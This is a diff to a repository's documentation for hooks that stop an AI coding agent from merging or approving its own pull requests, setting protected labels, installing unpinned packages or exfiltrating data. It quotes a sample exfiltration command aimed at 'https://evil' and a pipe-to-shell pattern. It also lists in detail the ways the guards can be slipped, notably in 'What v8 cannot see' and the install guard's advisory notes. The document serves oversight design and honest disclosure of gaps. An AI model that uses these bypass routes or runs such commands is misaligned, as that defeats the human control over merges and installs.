@@ -8,6 +8,24 @@ Project-scoped hooks configured in `.claude/settings.json`. They guard Claude's 
 
 Runs before every tool call. Exit 2 = block with reason. Exit 0 = allow.
 
+**"Bash" below means any call that carries a shell command** (TOD-203). Monitor and the
+desktop app's terminal each run one, and so can a tool nobody has heard of yet. So one
+function (`_shell_call`) reads the command a call *carries*, whatever the tool is called, and
+hands every rule the same text: a `command`, `cmd` or `argv`, a program beside its `args`, a
+list of lines, however deep in the input. No rule asks for the tool's name, and a battery case
+keeps it so. A command that is only *written down* runs nothing and is not read: one a page
+keeps for a person to run (`data`, `payload`), or a helper's answer to the session that asked.
+A known shell tool whose `command` is not text is refused.
+
+**A call the hook cannot judge in time is refused too** (TOD-203; the deadline is the kit's,
+KIT-684). When a hook takes longer than the `timeout` in `.claude/settings.json` (10 seconds),
+Claude Code runs the tool unjudged. One stuck `git`, or a command with enough padding, is
+enough for that. So the hook stops itself after 7 seconds and refuses, with a 1-second
+backstop behind it. A very long line could hold even that up: on Python 3.9 a search does not
+stop for the timer. So a command with a line of more than 20,000 characters is refused before
+any rule reads it. Long lines count together, by the square of their length. Put such text in
+a file, and name the file. The battery times both against the settings' own `timeout`.
+
 | What it blocks | Tool | Pattern | Why |
 |---|---|---|---|
 | Edit/Write while on `main`/`master` | Edit/Write | repo branch is protected + file is inside the project | Forces the feature-branch workflow automatically (`docs/COLLABORATION.md`) — keeps `main` clean for collaborators |
@@ -17,11 +35,13 @@ Runs before every tool call. Exit 2 = block with reason. Exit 0 = allow.
 | **Shell rewrite of the hook machinery** | Bash | redirect into / `sed -i` / `cp`·`mv`·`rm`·`tee` / `git checkout`·`restore`·`reset`·`clean` / any `python`·`node`·`ruby` naming `.claude/hooks/**` or `.claude/settings*.json` **inside this project** | Same as above via the Bash arm. Reads (`cat`, `grep`, `sed -n`) and `git add`/`git commit` are **not** matched, so a session can still stage/commit a hook change authored the right way. Scoped to *this* checkout since v5 — another repo's hooks are not ours |
 | **Writing a protected git ref, or repointing `origin`** | Bash, Edit/Write | `git update-ref`·`replace`·`fast-import`·`filter-branch`; `symbolic-ref`/`branch -f`·`-D`·`-M` naming `main`/`master`; a `fetch`/`pull` **refspec** whose destination is a protected ref; `git remote set-url`·`set-head`·`rename`·`remove` on `origin`; `git config remote.origin.url` (writes only); any mutation of `.git/**` — refs, `packed-refs`, `config`, `HEAD`, `logs`, `worktrees` | **Config anchor (TOD-111, from kit PR #39).** Guards deliberately read values from the **committed default branch** rather than the worktree — `delivery.json`, the merged-PR base, the changed-file set a review is judged against — which only means something while the *ref* is not model-writable. One `git update-ref` moves `origin/main` to a commit of the session's own making, and every one of those guards then reads config the session wrote — `dispatch.pinsRoot` included, which is where the **pin** is looked for. Reads (`git log`, `git diff origin/main...HEAD`, `cat .git/config`, `git config --get`) and a plain `git fetch` — the one honest writer of `origin/main` — stay allowed. `.gitignore` and `.github/` are matched component-wise and never caught |
 | **Invoking `pipeline_dispatch_local.py`** | Bash | the script named by any command except a read or `--selftest` | It writes the dispatcher **pin**, and a session that can place its own pin can retarget itself at another ticket or widen its own scope fence (`docs/PIPELINE-CONTRACT.md` §3). The script's own agent-environment check is tamper-*evident*, not tamper-proof — same user, same environment — so enforcement lives here. A human runs it from their own terminal |
+| **Merging a pull request, or switching on its auto-merge** | Bash | `gh pr merge` in any form but `--disable-auto`; a write to `…/pulls/N/merge` from `gh api`, `curl` or `wget`, in the method spellings they parse (`curl -T` is a PUT too) or with a method the hook cannot read; the GraphQL mutations `mergePullRequest`, `enablePullRequestAutoMerge` and `enqueuePullRequest` | **Merging is a person's action.** `--auto` still means the session caused the merge. Branch protection decides *what* may merge (the required checks), not *who* merges it, so the API half is refused by the same rule (the kit's, KIT-897). Reading stays allowed: a pull request, its checks, its merge state (a GET of the merge endpoint, any GraphQL query). So does `disablePullRequestAutoMerge`, which only undoes an auto-merge |
 | **Approving a pull request** | Bash | `gh pr review` with `--approve`, `--approve=true`, `-a`, or a shorthand **cluster** containing `a` (`-ab`); a **bare** `gh pr review` (its event is chosen at an interactive prompt this hook cannot see, so it fails closed); `POST …/pulls/N/reviews` with `event=APPROVE` or an **opaque** `--input` body, in `gh api`, GraphQL (`addPullRequestReview`) and raw `curl` form | **PR self-approval (TOD-111, from kit PR #50).** An approval is not a status bit — it is a claim to the next reader that *somebody else* looked at the work. Measured, not assumed: `main` requires **0** approving reviews, so this is not a merge unlock today; it stops a session's own PR from *reading as reviewed* to Braeden when he merges it by hand, and it is one branch-protection setting away from being an unlock. `--comment` and `--request-changes` stay reachable (neither manufactures a human signal), as do reading reviews and `--add-reviewer`, which *asks* for a review rather than gives one. Distinct from the pipeline's `self-approval` guard below, which refuses a **tracker** move into `ready` |
 | **Applying or removing a protected label** | Bash | `hooks-change`, `agent:*`, `blocked:*`, `provenance:*` — via `gh pr/issue edit`·`create`·`new` `--label`/`--add-label`/`--remove-label`/`-l` (including `=` form and comma-separated lists), or a write to `…/issues/N/labels` (including an opaque `--input` body) | **Protected labels (TOD-111, from kit PR #40).** `hooks-change` is what turns CI's **Hooks change guard** green, so a session that can apply it acknowledges its own guard-machinery change — the one thing that gate exists to prevent. `agent:*`/`blocked:*`/`provenance:*` are dispatcher-owned (`docs/PIPELINE-CONTRACT.md` §6); the pipeline's `lifecycle-label` guard refuses the same four classes through a **tracker MCP** (until KIT-241's second review it covered only `agent:*`/`blocked:*` there, so `provenance:*` and `hooks-change` passed by name and by ID), and the same write as a `gh` command was unguarded and cheaper. Reading and listing labels is fine, so is labelling with anything outside the protected set, and so is `gh label create` — **defining** a label is setup, not acknowledgement |
+| **A merge, an approval or a protected label by a connected tool** | Any tool | a call whose *name*, and then whose *input*, says that a pull request is merged, set to auto-merge, queued to merge or approved, or that sets one of the labels above on it. Today's names: Linear's `MergePullRequest`, `EnablePullRequestAutoMerge`, `SubmitPullRequestReview` and `UpdatePullRequest` (its `addLabels`); GitHub's `merge_pull_request`, `enable_pull_request_auto_merge`, `pull_request_review_write` and `issue_write`; the desktop app's `set_auto_merge` | **The three rows above, with no shell in sight** (TOD-203, from the kit's KIT-984). No tool is listed by name, because a name is its server's to change. These pass: merging two issue labels, listing merged pull requests, reading a merge state, asking for a review, a review that comments or asks for changes, and turning auto-merge **off**. A review whose decision the hook cannot read is refused, as the bare `gh pr review` is, and so is a pull request's label given only by its ID: give the name. A code host's issue tools count, because a pull request is an issue there. A tracker's ticket does not: its labels are the pipeline guards' (below). See v8 |
 | `rm -rf` / `rm --recursive` | Bash | `rm` with recursive+force flags | Accidental mass deletion |
 | `curl/wget \| bash` | Bash | pipe to shell | Supply-chain attack vector (inbound) |
-| **Installing or fetching a package in a form no lockfile pins** | Bash | adding, updating or re-resolving (`npm install [pkg]`, bare `npm install`, `npm update`, `npm audit fix`, `npm init <initializer>`, `pnpm add`, `yarn add`, bare `yarn`, `bun add`, `pip install`, `python -m pip install`, `uv add`, `uv sync` without `--locked`, `poetry add`, `conda install`, `brew install\|upgrade\|tap`, `gem install`, `cargo install\|add`, `go get`, `go install x@v`, `deno add`), and fetch-and-run (`npx`/`npm exec`/`bunx` of a tool the project does not have, `pnpm dlx`, `uvx`, `pipx run`). The whole table is `_PKG_TOOLS` in the hook | **Install guard (v7, from kit PR #679; ADR 2026-12-24). A session installs only what a lockfile already pins.** An install runs other people's code as this account: a package's install scripts at once, and the package itself at first import. Under `bypassPermissions` a session could add a package, or run one straight from a registry with `npx` (which installs without its prompt in a shell with no terminal), unasked; and a model can name a package that does not exist, which is how a squatted name gets installed. So choosing which code arrives is Braeden's step, like a merge: blocked → **print the command for him**. **Allowed:** each tool's lockfile-faithful install (`npm ci`, `pnpm install --frozen-lockfile`, `yarn install --immutable`, `bun install --frozen-lockfile`, `uv sync --locked`, `poetry install`, `pip install --require-hashes -r <file>`), every read (`npm ls`, `npm audit`, `brew list`), removals, and `npx <tool>` when the project already has the tool, looked for where npm itself looks: a command link in a `node_modules/.bin` at or above the command's directory, or the package, or the project's own name or `bin` command, in npm's **local prefix** (the first folder at or above the directory that holds a `package.json` or a `node_modules`). The directory is the payload's `cwd`, moved by each literal `cd`; one the hook cannot read fails **closed**, and `npx --no` never downloads. `--help` or `-h` allows a command only among the tool's own options, before the first word that is not an option: `npm install --help` prints help, while `npx cowsay --help` still fetches `cowsay` and is judged like any other. **Reads the raw command** through a shell lexer (the kit's, new to this file, and this guard is its only reader), so a grep pattern, an echo, a heredoc body or a commit message that only names an install is one word of another command; wrappers (`sudo`, `env`, `xargs`), `sh -c`, `eval`, `$(…)`, `python -m pip` and `corepack <tool>` are followed, four levels down. A human sets `INSTALL_GUARD_ON = False` in the hook to let sessions add packages. **Two differences from the kit's guard:** it reads the **Bash tool only** (the kit reads a command whichever tool carries it; this hook has no such routing for any shell rule, so a command sent through `Monitor` or the desktop app's terminal is read by none of them, and two battery cases pin that), and the local-prefix rule is stricter than the kit's any-folder-above rule, which allowed `npx <package>` from a worktree nested in the main checkout when only the main checkout has the package (npm asks the registry there; measured with npm 10.9.8). **Advisory**, like every Bash guard: a tool named by a variable (a variable in its path alone does not hide it: `$DIR/npm install x` is blocked), an install inside a script or a `package.json` script, a value flag the table does not know placed before the subcommand, a tool or a subcommand the table does not list (`pip download`, `go run pkg@version`, `deno run <url>`, `apt-get`), and a lockfile entry written by hand then installed with `npm ci` all get past it. What holds is review of the lockfile diff, CI's own clean install, `ignore-scripts` and, for a dispatched session, the sandbox's network allowlist |
+| **Installing or fetching a package in a form no lockfile pins** | Bash | adding, updating or re-resolving (`npm install [pkg]`, bare `npm install`, `npm update`, `npm audit fix`, `npm init <initializer>`, `pnpm add`, `yarn add`, bare `yarn`, `bun add`, `pip install`, `python -m pip install`, `uv add`, `uv sync` without `--locked`, `poetry add`, `conda install`, `brew install\|upgrade\|tap`, `gem install`, `cargo install\|add`, `go get`, `go install x@v`, `deno add`), and fetch-and-run (`npx`/`npm exec`/`bunx` of a tool the project does not have, `pnpm dlx`, `uvx`, `pipx run`). The whole table is `_PKG_TOOLS` in the hook | **Install guard (v7, from kit PR #679; ADR 2026-12-24). A session installs only what a lockfile already pins.** An install runs other people's code as this account: a package's install scripts at once, and the package itself at first import. Under `bypassPermissions` a session could add a package, or run one straight from a registry with `npx` (which installs without its prompt in a shell with no terminal), unasked; and a model can name a package that does not exist, which is how a squatted name gets installed. So choosing which code arrives is Braeden's step, like a merge: blocked → **print the command for him**. **Allowed:** each tool's lockfile-faithful install (`npm ci`, `pnpm install --frozen-lockfile`, `yarn install --immutable`, `bun install --frozen-lockfile`, `uv sync --locked`, `poetry install`, `pip install --require-hashes -r <file>`), every read (`npm ls`, `npm audit`, `brew list`), removals, and `npx <tool>` when the project already has the tool, looked for where npm itself looks: a command link in a `node_modules/.bin` at or above the command's directory, or the package, or the project's own name or `bin` command, in npm's **local prefix** (the first folder at or above the directory that holds a `package.json` or a `node_modules`). The directory is the one the call names for its shell (the app's terminal has a `cwd` of its own), else the payload's `cwd`, moved by each literal `cd`; one the hook cannot read fails **closed**, and `npx --no` never downloads. `--help` or `-h` allows a command only among the tool's own options, before the first word that is not an option: `npm install --help` prints help, while `npx cowsay --help` still fetches `cowsay` and is judged like any other. **Reads the raw command** through a shell lexer (the kit's, new to this file, and this guard is its only reader), so a grep pattern, an echo, a heredoc body or a commit message that only names an install is one word of another command; wrappers (`sudo`, `env`, `xargs`), `sh -c`, `eval`, `$(…)`, `python -m pip` and `corepack <tool>` are followed, four levels down. A human sets `INSTALL_GUARD_ON = False` in the hook to let sessions add packages. **One difference from the kit's guard:** the local-prefix rule is stricter than the kit's any-folder-above rule, which allowed `npx <package>` from a worktree nested in the main checkout when only the main checkout has the package (npm asks the registry there; measured with npm 10.9.8). **Advisory**, like every Bash guard: a tool named by a variable (a variable in its path alone does not hide it: `$DIR/npm install x` is blocked), an install inside a script or a `package.json` script, a value flag the table does not know placed before the subcommand, a tool or a subcommand the table does not list (`pip download`, `go run pkg@version`, `deno run <url>`, `apt-get`), a lockfile entry written by hand then installed with `npm ci`, and a command that another tool carries where the hook does not look for one (v8) all get past it. What holds is review of the lockfile diff, CI's own clean install, `ignore-scripts` and, for a dispatched session, the sandbox's network allowlist |
 | **Outbound exfiltration** | Bash | `curl`/`wget`/`scp`/`sftp`/`nc` to a **non-allowlisted** host *plus* an upload/data flag (`-d`/`--data`/`--post-*`/`-F`/`-T`/`@file`), a `$var`-in-URL, or a raw socket / scp push | **GAP 3 (egress).** Under bypassPermissions `curl -d @.env.local https://evil` runs with no prompt. Allowlist: localhost/loopback, `*.github.com`, `*.githubusercontent.com`, `api.anthropic.com`, `*.supabase.co/.com` (domain-boundary suffix match, so `evil-github.com` is **not** allowed). Plain inbound GETs/downloads stay allowed |
 | `git add planning/` | Bash | staging forbidden paths | `planning/` is gitignored reference; leaking it would publish EisenClaw source |
 | `git add .env*` (non-example) | Bash | staging real env files | Secrets leak via git |
@@ -123,12 +143,13 @@ Runs before every tool call. Exit 2 = block with reason. Exit 0 = allow.
 > shell lexer it reads a command through are the kit's (its PR #679, at kit `804116d`),
 > lifted out of the kit's file by name rather than retyped. The lexer is new to this file
 > and the install guard is its only reader; every other Bash guard here still reads a
-> command with regular expressions. Two things differ from the kit's guard, both in the row:
-> it reads the **Bash tool only**, and it judges `npx <package>` in npm's **local prefix**.
+> command with regular expressions. Two things differed from the kit's guard: it read the
+> **Bash tool only** (until v8, below), and it judges `npx <package>` in npm's **local
+> prefix** (in the row).
 > Verified by a 1,019-case battery (`npm run test:hooks`), of which **510 are new**: 305
 > lifted from the kit's battery, and 205 that exist only here (the local-prefix cases, a
 > case for each rule of how the lexer reads a line, the payload's `cwd`, `cd ~` through a
-> faked account home, and two that pin the Bash-only gap). The **315** that assert a block
+> faked account home, and two that pinned the Bash-only gap). The **315** that assert a block
 > or a reason all fail against the pre-change hook; the other 195 assert an allow and
 > cannot fail before the guard exists. All 509 pre-existing cases still pass against the
 > new hook. New cases failing first is not proof, so the code was also broken on purpose,
@@ -141,6 +162,59 @@ Runs before every tool call. Exit 2 = block with reason. Exit 0 = allow.
 > is read, while the text on both sides is still read as shell. No command was found whose
 > verdict any of them changes. 30,000 generated command lines raised nothing, and none
 > ran long.
+
+> **v8 (2026-12-24) — a merge by command, API or connected tool; a shell by any name
+> (TOD-203).** Ported from the kit (KIT-684, KIT-897, KIT-984), word for word but for a few
+> places.
+> **(1) The API.** The merge guard reads the same merge sent to GitHub's API, not only
+> the `gh` subcommand. **(2) Connected tools.** A code host's, a tracker's and the desktop
+> app's own tools merge, approve and label with no command to read. A list of their names
+> would go stale without a sound: Linear renamed `merge_diff` to `MergePullRequest`. So
+> the hook reads the *words* of a name, however they are joined, and then the input, and
+> asks what they say is **done to a pull request**. It refuses the act, never the word. A
+> tool not named for a pull request is told to `merge` things all day (a page's record, a
+> sheet's cells), so there an order counts only where it is about a pull request: the
+> object it stands in, or one around it, points at one and names nothing else to act on.
+> What is only *written* (`data`, `payload`, `links`) gives no order. **(3) Any shell.**
+> Five places asked whether the tool was called `Bash`; now none does (see the top of this
+> page). So the install guard of v7 reads every shell too, and it judges `npx` in the
+> folder that the call names for its shell, if it names one. **(4) The tracker's current
+> names,** below under *Pipeline guards*. **(5) A quoted value after `-F`.** To `git` it is a
+> file's name, and `_strip_prose` blanks it. To `gh api` it is a field of the request, so the
+> merge, approval and label rules read a command twice: as ever, and with these values left
+> in. No other rule sees them. **(6)** An input nested too deep to read is refused, and
+> **(7)** so is a call that takes too long to judge (see the top of this page). Verified by a
+> 1,696-case battery (`npm run test:hooks`), of which **679 are new**. Of those, the
+> **356** that ask for something the hook did not do before all fail against the pre-change
+> hook; the rest pin what must stay as it is, ordinary work above all. Of the 1,019
+> pre-existing cases, 1,017 still pass as they were. The other two pinned as allowed what v7
+> could not see, an install by Monitor and one by the app's terminal. They are refusals
+> now, and stand among the new ones.
+
+**What v8 cannot see.** These rules are a first line over names and shapes. The durable layer
+is in the repository's settings, and in not giving a session a tool that can merge. These get
+past them:
+
+- a tool whose name does not say what it does, one that sends any request to an API, and one
+  that runs another tool by its name;
+- an order to a tool not named for a pull request, when it stands in a sentence, in what is
+  written (`data`, `payload`), beside something else to act on (`path`, `ref`), or apart from
+  the pull request it is about;
+- a command in a field with another name (`script`, `code`, `input`, `text`), or one typed
+  into a program that is already running;
+- an API request whose query is held in a file, a script that calls the API, a respelt path,
+  mutation or method flag, and quotes set so that a command reads as part of a message;
+- a click in a browser, an automation that merges, and another agent told to;
+- a merge of the branch with no pull request named, and a new list of a pull request's labels
+  that leaves a protected one out;
+- the folder of a terminal tab that is open already: no call says where earlier commands left
+  it, so an `npx` there is judged in the session's folder;
+- an install in a tool that takes a list of command lines, after a line that leaves a quote or
+  a heredoc open: the install guard reads the list as one text;
+- a ticket tool whose name has a reading word (`find`, `query`) and no writing word that the
+  hook knows (`FindAndReplaceIssue`, `ReplaceIssuesByQuery`), or has one only after it
+  (`FindCloseIssue`). The ticket rules take it for a read, whatever it carries: another
+  ticket, a state by its name, `ready`, a protected label. No tool of today has such a name.
 
 ### Pipeline guards (v5) — optional, off unless `delivery.json` exists
 
@@ -181,6 +255,19 @@ session can move for the next one (KIT-240): a pin planted under a moved `$HOME`
 is not read. Neither the branch name, a PR body, nor an environment variable is
 authority for any of it.
 
+**The tracker's tools are known by the words of their names** (TOD-203). `CreateIssue`,
+`create-issue` and `create_issue` are one verb. A verb whose object is an issue
+(`EditIssue`, `BulkUpdateIssue`, `ResolveIssue`) is an issue write without being on any
+list. An unknown verb that carries a configured ID, a protected label or a ticket's number
+is treated as a write; one that carries none of them is not seen. Nor is one beside a
+reading word, whatever it carries: `FindAndReplaceIssue` and `ReplaceIssuesByQuery` pass
+for a read. So does `FindCloseIssue`, because the reading word comes first. A name that
+says `resolve` never does: to resolve a ticket is to close it. A state given by its ID
+inside an object (`state: {id: …}`) is by ID. **Linear's current tools take an issue by
+UUID only**, and neither a pin nor a folder name holds one. So a supervised session's
+`UpdateIssue` is refused even on its own ticket: it asks for the change in a comment, which
+still works.
+
 **Fail direction.** Write-blocking guards fail **closed** — including on an
 *expired* pin in ticket mode, because a lapsed binding is broken (unlike one never
 claimed) and otherwise simply *waiting* would be an escape. Checks that merely
@@ -207,7 +294,7 @@ pinned `ticket` rules:
 
 | Write | Own ticket | Another ticket | No resolvable target |
 |---|---|---|---|
-| issue create (`create_issue`, a `save_issue` with no target) | — | — | **deny** |
+| issue create (`create_issue` or `CreateIssue`, a `save_issue` with no target) | — | — | **deny** |
 | issue write | allow; its description / title / ACs (a `patch` included) **deny**; a state set by name **deny** | **deny** | **deny** |
 | comment, attachment | allow | **deny** | allow (reporting) |
 | any write setting or clearing a protected label (`agent:*`, `blocked:*`, `provenance:*`, `hooks-change`) | **deny** | **deny** | **deny** |
